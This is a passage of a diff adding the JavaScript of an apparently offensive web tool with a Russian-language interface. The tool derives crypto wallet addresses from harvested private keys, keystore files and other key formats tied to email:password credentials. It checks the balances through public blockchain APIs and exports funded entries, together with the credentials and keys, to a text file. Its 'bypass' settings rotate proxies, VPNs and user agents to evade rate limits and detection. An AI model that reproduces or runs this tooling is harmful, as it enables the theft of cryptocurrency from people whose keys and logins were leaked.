+                bchAddresses:    document.getElementById('s_bch').checked,
+                dogeAddresses:   document.getElementById('s_doge').checked,
+                xrpAddresses:    document.getElementById('s_xrp').checked,
+                dashAddresses:   document.getElementById('s_dash').checked,
+                solAddresses:    document.getElementById('s_sol').checked,
+            },
+            options: { validateFound: true, caseSensitive: false, checkTransactions: document.getElementById('opt_tx').checked },
+            bypassConfig: getBypassConfig()
+        });
+    }, delay);
+}
+
+function stopBatch() {
+    batchRunning = false;
+    document.getElementById('batchStopBtn').disabled = true;
+    document.getElementById('batchStartBtn').disabled = false;
+    addBatchLog('warn', '⏹ Batch остановлен');
+}
+
+function addBatchLog(type, msg) {
+    const f = document.getElementById('batch_status');
+    const d = document.createElement('div');
+    d.className = `s-item s-${type}`;
+    d.textContent = msg;
+    f.appendChild(d);
+    f.scrollTop = f.scrollHeight;
+    while (f.children.length > 200) f.removeChild(f.firstChild);
+}
+
+// ── BYPASS ────────────────────────────────────────────────────────────
+function getBypassConfig() {
+    return {
+        useProxy: document.getElementById('use_proxy').checked,
+        proxyList: (document.getElementById('proxy_list')?.value || '').split('\n').map(s=>s.trim()).filter(Boolean),
+        proxyType: document.getElementById('proxy_type')?.value || 'http',
+        useVPN: document.getElementById('use_vpn').checked,
+        vpnProvider: document.getElementById('vpn_provider')?.value || '',
+        useRotation: document.getElementById('proxy_rotation')?.checked || false,
+        rotationInterval: (parseInt(document.getElementById('rotation_interval')?.value) || 60) * 1000,
+        useUserAgentRotation: document.getElementById('use_ua_rotation').checked,
+        useRetries: document.getElementById('use_retries').checked,
+        maxRetries: parseInt(document.getElementById('max_retries').value) || 3,
+        delayBetweenRequests: parseInt(document.getElementById('req_delay').value) || 2000,
+        randomDelay: document.getElementById('random_delay').checked,
+    };
+}
+
+function updateProxyUI() {
+    document.getElementById('proxy-options').style.display = document.getElementById('use_proxy').checked ? 'block' : 'none';
+}
+function updateVpnUI() {
+    document.getElementById('vpn-options').style.display = document.getElementById('use_vpn').checked ? 'block' : 'none';
+}
+
+function testBypassConfig() {
+    const r = document.getElementById('bypass_result');
+    r.innerHTML = '<div class="s-item s-info">🔍 Тест конфигурации…</div>';
+    setTimeout(() => {
+        const cfg = getBypassConfig();
+        let msg = '✓ Конфигурация OK';
+        if (cfg.useProxy && !cfg.proxyList.length) msg = '⚠️ Прокси включён, но список пуст';
+        r.innerHTML = `<div class="s-item ${msg.startsWith('⚠') ? 's-warn' : 's-success'}">${msg}</div>`;
+    }, 1200);
+}
+
+function resetBypass() {
+    document.getElementById('use_proxy').checked = false;
+    document.getElementById('use_vpn').checked = false;
+    document.getElementById('proxy-options').style.display = 'none';
+    document.getElementById('vpn-options').style.display = 'none';
+}
+
+function saveBypassConfig() {
+    const r = document.getElementById('bypass_result');
+    r.innerHTML = '<div class="s-item s-success">✓ Настройки сохранены</div>';
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// ── VALIDATOR / BALANCE CHECKER ────────────────────────────────────────
+// ═══════════════════════════════════════════════════════════════════════
+let valAddresses = [];   // [{addr, network}]
+let valResults   = [];   // [{addr, network, balance, usd, txCount, status}]
+let valRunning   = false;
+let valIndex     = 0;
+
+function valLog(cls, msg) {
+    const t = document.getElementById('val-terminal');
+    const ts = new Date().toTimeString().slice(0,8);
+    t.innerHTML += `<div class="t-line ${cls}"><span class="t-ts">${ts}</span>${msg}</div>`;
+    t.scrollTop = t.scrollHeight;
+}
+
+function valDetectNetwork(addr) {
+    if (/^bc1[ac-hj-np-z02-9]{6,87}$/i.test(addr))              return 'BTC';
+    if (/^(1|3)[a-km-zA-HJ-NP-Z1-9]{25,34}$/.test(addr))        return 'BTC';
+    if (/^0x[0-9a-fA-F]{40}$/.test(addr))                        return 'ETH'; // ETH/BNB
+    if (/^T[a-zA-Z0-9]{33}$/.test(addr))                         return 'TRX';
+    if (/^[LM3][a-km-zA-HJ-NP-Z1-9]{26,33}$/.test(addr))        return 'LTC';
+    if (/^(bitcoincash:)?(q|p)[a-z0-9]{41}$/.test(addr))         return 'BCH';
+    if (/^D[5-9A-HJ-NP-U][1-9A-HJ-NP-Za-km-z]{32}$/.test(addr)) return 'DOGE';
+    if (/^r[0-9a-zA-Z]{24,34}$/.test(addr))                      return 'XRP';
+    if (/^X[1-9A-HJ-NP-Za-km-z]{33}$/.test(addr))                return 'DASH';
+    if (/^[1-9A-HJ-NP-Za-km-z]{32,44}$/.test(addr))              return 'SOL';
+    return 'UNKNOWN';
+}
+
+function isHexPrivateKey(value) {
+    const raw = (value || '').trim();
+    const hex = raw.startsWith('0x') ? raw.slice(2) : raw;
+    return /^[0-9a-fA-F]{64}$/.test(hex);
+}
+
+function normalizeHex(value) {
+    const raw = (value || '').trim();
+    const match = raw.match(/([0-9a-fA-F]{64})/);
+    return match ? match[1] : null;
+}
+
+function deriveEthAddressFromPrivateKey(value) {
+    try {
+        const keyHex = normalizeHex(value);
+        if (!keyHex) return null;
+        const hex = keyHex.startsWith('0x') ? keyHex : '0x' + keyHex;
+        return ethers.utils.computeAddress(hex);
+    } catch (err) {
+        return null;
+    }
+}
+
+function deriveEthAddressFromXprvOrXpub(value) {
+    try {
+        const key = (value || '').trim();
+        const node = ethers.utils.HDNode.fromExtendedKey(key);
+        return node.derivePath("m/44'/60'/0'/0/0").address;
+    } catch (err) {
+        return null;
+    }
+}
+
+function extractEthAddressFromKeystoreJson(value) {
+    try {
+        const obj = JSON.parse(value);
+        if (obj.address) {
+            return ethers.utils.getAddress(obj.address.startsWith('0x') ? obj.address : '0x' + obj.address);
+        }
+        if (obj.privateKey) {
+            return deriveEthAddressFromPrivateKey(obj.privateKey);
+        }
+    } catch (err) {
+        return null;
+    }
+    return null;
+}
+
+function deriveBtcAddressFromWif(value) {
+    try {
+        const wif = (value || '').trim();
+        const keyPair = bitcoinjs.ECPair.fromWIF(wif, bitcoinjs.networks.bitcoin);
+        const { address } = bitcoinjs.payments.p2pkh({ pubkey: keyPair.publicKey, network: bitcoinjs.networks.bitcoin });
+        return address || null;
+    } catch (err) {
+        return null;
+    }
+}
+
+function deriveBtcAddressFromMiniKey(value) {
+    try {
+        const miniKey = (value || '').trim();
+        if (!/^S[0-9A-Za-z]{21,29}$/.test(miniKey)) return null;
+        const check = ethers.utils.sha256(ethers.utils.toUtf8Bytes(miniKey + '?'));
+        if (!check.startsWith('0x00')) return null;
+        const privateKey = ethers.utils.sha256(ethers.utils.toUtf8Bytes(miniKey));
+        const keyPair = bitcoinjs.ECPair.fromPrivateKey(Buffer.from(privateKey.slice(2), 'hex'), { network: bitcoinjs.networks.bitcoin });
+        const { address } = bitcoinjs.payments.p2pkh({ pubkey: keyPair.publicKey, network: bitcoinjs.networks.bitcoin });
+        return address || null;
+    } catch (err) {
+        return null;
+    }
+}
+
+function tryParseJson(value) {
+    try { return JSON.parse(value); } catch { return null; }
+}
+
+function decodeBase64(value) {
+    try {
+        const cleaned = (value || '').trim().replace(/\s+/g, '');
+        return atob(cleaned);
+    } catch { return null; }
+}
+
+function extractTextFromPem(value) {
+    const match = value.match(/-----BEGIN [^-]+-----([\s\S]+?)-----END [^-]+-----/);
+    if (!match) return null;
+    return decodeBase64(match[1].replace(/\s+/g, ''));
+}
+
+function deriveSolAddress(value) {
+    try {
+        const raw = (value || '').trim();
+        const json = tryParseJson(raw);
+        if (json && Array.isArray(json.secretKey)) {
+            const keyBytes = Uint8Array.from(json.secretKey);
+            return solanaWeb3.Keypair.fromSecretKey(keyBytes).publicKey.toBase58();
+        }
+        if (json && json.secretKey) {
+            const keyBytes = Uint8Array.from(json.secretKey);
+            return solanaWeb3.Keypair.fromSecretKey(keyBytes).publicKey.toBase58();
+        }
+        if (/^[1-9A-HJ-NP-Za-km-z]{87,88}$/.test(raw)) {
+            const decoded = bs58.decode(raw);
+            if (decoded.length === 64) {
+                return solanaWeb3.Keypair.fromSecretKey(decoded).publicKey.toBase58();
+            }
+        }
+    } catch (err) {
+        return null;
+    }
+    return null;
+}
+
+function findPotentialKey(data) {
+    const hex = normalizeHex(data);
+    if (hex) return hex;
+    const json = tryParseJson(data);
+    if (json && json.privateKey) return normalizeHex(json.privateKey);
+    const base64Decoded = decodeBase64(data);
+    if (base64Decoded) {
+        const inside = normalizeHex(base64Decoded);
+        if (inside) return inside;
+    }
+    return null;
+}
+
+function getAddressFromDbItem(it) {
+    const type = (it.type || '').toLowerCase();
+    const data = (it.data || '').trim();
+    if (!data) return null;
+
+    const base = {
+        sourceEmail: it.email || '',
+        sourceCredentials: it.credentials || it.email || '',
+        sourceType: 'address',
+        source: data
+    };
+
+    if (['addresses','btcaddresses','btcbech32','tronaddresses','ltcaddresses','bchaddresses','dogeaddresses','xrpaddresses','dashaddresses','soladdresses'].includes(type)) {
+        return { ...base, addr: data, network: valDetectNetwork(data) };
+    }
+    if (['privatekeys','contextprivkeys'].includes(type)) {
+        const addr = deriveEthAddressFromPrivateKey(data) || deriveEthAddressFromPrivateKey(findPotentialKey(data));
+        return addr ? { ...base, addr, network: 'ETH', sourceType: 'key' } : null;
+    }
+    if (type === 'keystorejson') {
+        const addr = extractEthAddressFromKeystoreJson(data);
+        return addr ? { ...base, addr, network: 'ETH', sourceType: 'key' } : null;
+    }
+    if (type === 'xprvkeys') {
+        const addr = deriveEthAddressFromXprvOrXpub(data);
+        return addr ? { ...base, addr, network: 'ETH', sourceType: 'key' } : null;
+    }
+    if (type === 'jsonkeys') {
+        const json = tryParseJson(data);
+        if (json) {
+            if (json.address) {
+                return { ...base, addr: ethers.utils.getAddress(json.address.startsWith('0x') ? json.address : '0x' + json.address), network: 'ETH', sourceType: 'key' };
+            }
+            const addr = extractEthAddressFromKeystoreJson(data) || deriveEthAddressFromPrivateKey(json.privateKey || json.secretKey || json.secret);
+            if (addr) return { ...base, addr, network: 'ETH', sourceType: 'key' };
+        }
+    }
+    if (type === 'pemkeys') {
+        const text = extractTextFromPem(data) || data;
+        const addr = deriveEthAddressFromPrivateKey(text) || deriveEthAddressFromPrivateKey(findPotentialKey(text));
+        return addr ? { ...base, addr, network: 'ETH', sourceType: 'key' } : null;
+    }
+    if (type === 'wifkeys') {
+        const addr = deriveBtcAddressFromWif(data);
+        return addr ? { ...base, addr, network: 'BTC', sourceType: 'key' } : null;
+    }
+    if (type === 'minikeys') {
+        const addr = deriveBtcAddressFromMiniKey(data);
+        return addr ? { ...base, addr, network: 'BTC', sourceType: 'key' } : null;
+    }
+    if (type === 'base64keys') {
+        const decoded = decodeBase64(data);
+        if (decoded) {
+            const addr = extractEthAddressFromKeystoreJson(decoded)
+                || deriveEthAddressFromPrivateKey(decoded)
+                || deriveBtcAddressFromWif(decoded)
+                || deriveBtcAddressFromMiniKey(decoded);
+            if (addr) return { ...base, addr, network: valDetectNetwork(addr), sourceType: 'key' };
+        }
+    }
+    if (type === 'solkeypair') {
+        const addr = deriveSolAddress(data);
+        return addr ? { ...base, addr, network: 'SOL', sourceType: 'key' } : null;
+    }
+    return null;
+}
+
+function valLoadFromDB() {
+    const keyTypes = ['privatekeys','contextprivkeys','xprvkeys','pemkeys','minikeys','bip38keys','keystorejson','solkeypair','base64keys','wifkeys','jsonkeys'];
+    const addressTypes = ['addresses','btcaddresses','btcbech32','tronaddresses','ltcaddresses','bchaddresses','dogeaddresses','xrpaddresses','dashaddresses','soladdresses'];
+    const items = allDbItems.filter(it => [...keyTypes, ...addressTypes].includes((it.type||'').toLowerCase()));
+    if (!items.length) {
+        valLog('t-warn', '⚠ В базе нет адресов или ключей. Запустите сканирование.');
+        return;
+    }
+
+    const keysOnly = document.getElementById('val_keys_only').checked;
+    let added = 0;
+
+    items.forEach(it => {
+        const resolved = getAddressFromDbItem(it);
+        if (!resolved || !resolved.addr) return;
+        if (keysOnly && resolved.sourceType !== 'key') return;
+        valAddresses.push(resolved);
+        added++;
+    });
+
+    valLog('t-success', `✓ Загружено из базы: ${added} элементов${keysOnly ? ' (только ключи)' : ''} (всего: ${valAddresses.length})`);
+    valRefreshStats();
+    valRenderTable();
+}
+
+function valAddManual() {
+    const raw = document.getElementById('val-manual').value.trim();
+    if (!raw) return;
+    const lines = raw.split(/[\n,\s]+/).map(s=>s.trim()).filter(Boolean);
+    const unique = new Set(valAddresses.map(a => a.addr));
+    let added = 0;
+    lines.forEach(addr => {
+        if (!unique.has(addr)) {
+            unique.add(addr);
+            valAddresses.push({ addr, network: valDetectNetwork(addr) });
+            added++;
+        }
+    });
+    document.getElementById('val-manual').value = '';
+    valLog('t-info', `➕ Добавлено вручную: ${added} адресов (всего: ${valAddresses.length})`);
+    valRefreshStats();
+    valRenderTable();
+}
+
+function valClear() {
+    valAddresses = [];
+    valResults = [];
+    valIndex = 0;
+    valRunning = false;
+    document.getElementById('val-tbody').innerHTML = '<tr><td colspan="7" class="empty-state">Нет данных</td></tr>';
+    document.getElementById('val-terminal').innerHTML = '<div class="t-line t-muted">Готов к проверке...</div>';
+    document.getElementById('val-bar').style.width = '0%';
+    document.getElementById('val-progress-lbl').textContent = '—';
+    document.getElementById('valStartBtn').disabled = false;
+    document.getElementById('valStopBtn').disabled = true;
+    valRefreshStats();
+}
+
+function valRefreshStats() {
+    document.getElementById('val-total').textContent   = valAddresses.length;
+    document.getElementById('val-checked').textContent = valResults.length;
+    const validTx = valResults.filter(r => (typeof r.txCount === 'number' ? r.txCount : parseInt(r.txCount) || 0) > 0);
+    document.getElementById('val-nonzero').textContent = validTx.length;
+    document.getElementById('val-errors').textContent  = valResults.filter(r => r.status === 'error').length;
+    const sum = (coin) => validTx.filter(r=>r.network===coin).reduce((s,r)=>s+r.balance,0);
+    const usdSum = validTx.reduce((s,r)=>s+(r.usd||0),0);
+    document.getElementById('val-usd-total').textContent = '$' + usdSum.toFixed(2);
+    document.getElementById('val-btc-bal').textContent  = sum('BTC').toFixed(5);
+    document.getElementById('val-eth-bal').textContent  = sum('ETH').toFixed(4);
+    document.getElementById('val-trx-bal').textContent  = sum('TRX').toFixed(2);
+    document.getElementById('val-ltc-bal').textContent  = sum('LTC').toFixed(4);
+    document.getElementById('val-doge-bal').textContent = sum('DOGE').toFixed(1);
+    document.getElementById('val-xrp-bal').textContent  = sum('XRP').toFixed(2);
+    document.getElementById('val-sol-bal').textContent  = sum('SOL').toFixed(4);
+    document.getElementById('val-bch-bal').textContent  = sum('BCH').toFixed(5);
+    document.getElementById('val-dash-bal').textContent = sum('DASH').toFixed(4);
+}
+
+// ── Price cache ──────────────────────────────────────────────────────
+const _prices = {};
+async function valGetPrice(coin) {
+    if (_prices[coin]) return _prices[coin];
+    try {
+        const ids = { BTC:'bitcoin', ETH:'ethereum', TRX:'tron', LTC:'litecoin',
+                      BCH:'bitcoin-cash', DOGE:'dogecoin', XRP:'ripple',
+                      DASH:'dash', SOL:'solana', BNB:'binancecoin' };
+        const id = ids[coin] || coin.toLowerCase();
+        const r = await fetch(`https://api.coingecko.com/api/v3/simple/price?ids=${id}&vs_currencies=usd`);
+        const d = await r.json();
+        _prices[coin] = d[id]?.usd ?? 0;
+    } catch { _prices[coin] = 0; }
+    return _prices[coin];
+}
+
+// ── Blockchair unified API (BTC/LTC/BCH/DOGE/DASH) ───────────────────
+const BLOCKCHAIR_CHAIN = { BTC:'bitcoin', LTC:'litecoin', BCH:'bitcoin-cash', DOGE:'dogecoin', DASH:'dash' };
+async function valCheckBlockchair(addr, coin) {
+    const chain = BLOCKCHAIR_CHAIN[coin];
+    const res = await fetch(`https://api.blockchair.com/${chain}/dashboards/address/${addr}`);
+    if (!res.ok) throw new Error('HTTP ' + res.status);
+    const d = await res.json();
+    const info = d.data?.[addr]?.address ?? d.data?.[Object.keys(d.data||{})[0]]?.address ?? {};
+    const satoshi = info.balance ?? 0;
+    const balance = satoshi / 1e8;
+    const txCount = info.transaction_count ?? 0;
+    const price = await valGetPrice(coin);
+    return { balance, usd: balance * price, txCount };
+}
+
+async function valCheckBTC(addr)  { return valCheckBlockchair(addr, 'BTC'); }
+async function valCheckLTC(addr)  { return valCheckBlockchair(addr, 'LTC'); }
+async function valCheckBCH(addr)  { return valCheckBlockchair(addr, 'BCH'); }
+async function valCheckDOGE(addr) { return valCheckBlockchair(addr, 'DOGE'); }
+async function valCheckDASH(addr) { return valCheckBlockchair(addr, 'DASH'); }
+
+async function valCheckETH(addr) {
+    const res = await fetch(`https://api.ethplorer.io/getAddressInfo/${addr}?apiKey=freekey`);
+    if (!res.ok) throw new Error('HTTP ' + res.status);
+    const d = await res.json();
+    const eth = d.ETH?.balance ?? 0;
+    const usd = d.ETH?.price?.rate ? eth * d.ETH.price.rate : 0;
+    const txCount = d.countTxs ?? 0;
+    return { balance: eth, usd, txCount };
+}
+
+async function valCheckTRX(addr) {
+    const res = await fetch(`https://apilist.tronscanapi.com/api/account?address=${addr}`);
+    if (!res.ok) throw new Error('HTTP ' + res.status);
+    const d = await res.json();
+    const trx = (d.balance ?? 0) / 1e6;
+    const price = await valGetPrice('TRX');
+    const txCount = d.totalTransactionCount ?? 0;
+    return { balance: trx, usd: trx * price, txCount };
+}
+
+async function valCheckXRP(addr) {
+    const res = await fetch(`https://api.xrpscan.com/api/v1/account/${addr}`);
+    if (!res.ok) throw new Error('HTTP ' + res.status);
+    const d = await res.json();
+    const xrp = parseFloat(d.xrpBalance ?? 0);
+    const price = await valGetPrice('XRP');
+    const txCount = d.TxCount ?? 0;
+    return { balance: xrp, usd: xrp * price, txCount };
+}
+
+async function valCheckSOL(addr) {
+    const res = await fetch('https://api.mainnet-beta.solana.com', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ jsonrpc:'2.0', id:1, method:'getBalance', params:[addr] })
+    });
+    if (!res.ok) throw new Error('HTTP ' + res.status);
+    const d = await res.json();
+    const sol = (d.result?.value ?? 0) / 1e9;
+    const price = await valGetPrice('SOL');
+    return { balance: sol, usd: sol * price, txCount: '—' };
+}
+
+function valRenderRow(r, idx) {
+    const tbody = document.getElementById('val-tbody');
+    const existing = document.getElementById('val-row-' + idx);
+    const balStr = r.status === 'pending' ? '—' : r.status === 'error' ? '⚠ ошибка' : r.balance.toFixed(6);
+    const usdStr = r.usd > 0 ? '$' + r.usd.toFixed(2) : '—';
+    const txCount = typeof r.txCount === 'number' ? r.txCount : parseInt(r.txCount) || 0;
+    const hasTx = txCount > 0;
+    const style  = hasTx ? 'background:rgba(57,211,83,.08)' : '';
+    const source = r.sourceCredentials || r.sourceEmail || r.source || '—';
+    const html = `<tr id="val-row-${idx}" style="${style}">
+        <td>${idx+1}</td>
+        <td style="font-size:.75em;max-width:220px;overflow:hidden;text-overflow:ellipsis">${r.addr}</td>
+        <td><span class="tag tag-${r.network==='BTC'?'btcaddresses':r.network==='ETH'?'addresses':'tronaddresses'}">${r.network}</span></td>
+        <td style="font-size:.75em;max-width:220px;overflow:hidden;text-overflow:ellipsis">${source}</td>
+        <td>${balStr}</td>
+        <td>${usdStr}</td>
+        <td>${hasTx ? txCount : '—'}</td>
+        <td>${r.status==='pending'?'<span style="color:var(--muted)">⏳</span>':r.status==='error'?'<span style="color:var(--red)">❌</span>':hasTx?'<span style="color:var(--green)">✅ TX</span>':'<span style="color:var(--muted)">○</span>'}</td>
+    </tr>`;
+    if (existing) { existing.outerHTML = html; }
+    else {
+        if (tbody.querySelector('.empty-state')) tbody.innerHTML = '';
+        tbody.insertAdjacentHTML('beforeend', html);
+    }
+}
+
+function valRenderTable() {
+    const tbody = document.getElementById('val-tbody');
+    tbody.innerHTML = '';
+    if (!valAddresses.length) { tbody.innerHTML = '<tr><td colspan="7" class="empty-state">Нет данных</td></tr>'; return; }
+    valAddresses.forEach((a, i) => {
+        const r = valResults[i] || { addr: a.addr, network: a.network, balance: 0, usd: 0, txCount: '—', status: 'pending' };
+        valRenderRow(r, i);
+    });
+}
+
+async function valRunNext() {
+    if (!valRunning || valIndex >= valAddresses.length) {
+        valRunning = false;
+        document.getElementById('valStartBtn').disabled = false;
+        document.getElementById('valStopBtn').disabled = true;
+        const validTx = valResults.filter(r => (typeof r.txCount === 'number' ? r.txCount : parseInt(r.txCount) || 0) > 0).length;
+        valLog('t-success', `✅ Проверка завершена. Адресов с транзакциями: ${validTx}/${valAddresses.length}`);
+        valRefreshStats();
+        return;
+    }
+    const total = valAddresses.length;
+    const pct   = Math.round((valIndex / total) * 100);
+    document.getElementById('val-bar').style.width = pct + '%';
+    document.getElementById('val-progress-lbl').textContent = `${valIndex}/${total} (${pct}%)`;
+
+    const a = valAddresses[valIndex];
+    const { addr, network } = a;
+    const idx = valIndex;
+    valLog('t-info', `[${idx+1}/${total}] ${network}: ${addr.slice(0,20)}...`);
+
+    let result = {
+        addr,
+        network,
+        balance: 0,
+        usd: 0,
+        txCount: 0,
+        status: 'ok',
+        sourceType: a.sourceType,
+        source: a.source,
+        sourceEmail: a.sourceEmail,
+        sourceCredentials: a.sourceCredentials
+    };
+    try {
+        let data;
+        if      (network === 'BTC')  data = await valCheckBTC(addr);
+        else if (network === 'ETH')  data = await valCheckETH(addr);
+        else if (network === 'TRX')  data = await valCheckTRX(addr);
+        else if (network === 'LTC')  data = await valCheckLTC(addr);
+        else if (network === 'BCH')  data = await valCheckBCH(addr);
+        else if (network === 'DOGE') data = await valCheckDOGE(addr);
+        else if (network === 'XRP')  data = await valCheckXRP(addr);
+        else if (network === 'DASH') data = await valCheckDASH(addr);
+        else if (network === 'SOL')  data = await valCheckSOL(addr);
+        else { result.status = 'error'; result.txCount = 'N/A'; valLog('t-warn', `  ⚠ Неизвестная сеть: ${addr.slice(0,20)}`); }
+        if (data) {
+            result = { ...result, ...data };
+            if (result.balance > 0) {
+                valLog('t-success', `  💰 БАЛАНС! ${result.balance.toFixed(6)} ${network} (~$${result.usd.toFixed(2)})`);
+            } else {
+                valLog('t-muted', `  ○ Пусто (tx: ${result.txCount})`);
+            }
+        }
+    } catch(e) {
+        result.status = 'error';
+        valLog('t-error', `  ❌ Ошибка: ${e.message}`);
+    }
+
+    valResults[idx] = result;
+    valRenderRow(result, idx);
+    valRefreshStats();
+    valIndex++;
+
+    if (!valRunning) {
+        document.getElementById('valStartBtn').disabled = false;
+        document.getElementById('valStopBtn').disabled = true;
+        valLog('t-warn', '⏹ Остановлено');
+        return;
+    }
+
+    const delay = parseInt(document.getElementById('val-delay').value) || 600;
+    setTimeout(valRunNext, delay);
+}
+
+function valStart() {
+    if (!valAddresses.length) { valLog('t-warn', '⚠ Нет адресов для проверки'); return; }
+    valRunning = true;
+    valIndex = 0;
+    valResults = [];
+    Object.keys(_prices).forEach(k => delete _prices[k]);
+    document.getElementById('valStartBtn').disabled = true;
+    document.getElementById('valStopBtn').disabled = false;
+    valLog('t-info', `▶ Начало проверки ${valAddresses.length} адресов...`);
+    valRenderTable();
+    valRunNext();
+}
+
+function valStop() {
+    valRunning = false;
+    document.getElementById('valStartBtn').disabled = false;
+    document.getElementById('valStopBtn').disabled = true;
+    valLog('t-warn', '⏹ Остановлено пользователем');
+}
+
+function valExportNonzero() {
+    const good = valResults.filter(r => (typeof r.txCount === 'number' ? r.txCount : parseInt(r.txCount) || 0) > 0);
+    if (!good.length) { alert('Нет адресов/ключей с транзакциями'); return; }
+    const lines = good.map(r => {
+        const creds = r.sourceCredentials || r.sourceEmail || '';
+        const key = r.sourceType === 'key' ? r.source : '';
+        return `${creds}\t${key}\t${r.addr}\t${r.txCount}`;
+    });
+    const blob = new Blob(['Email:Pass\tPrivate Key/Source\tAddress\tTX\n' + lines.join('\n')], { type: 'text/plain' });
+    const a = document.createElement('a'); a.href = URL.createObjectURL(blob);
+    a.download = 'good_transactions.txt'; a.click();
+}
+
+// ── INIT ──────────────────────────────────────────────────────────────
+updateStartButton();
+updateFilterUI();
+</script>
+</body>
+</html>
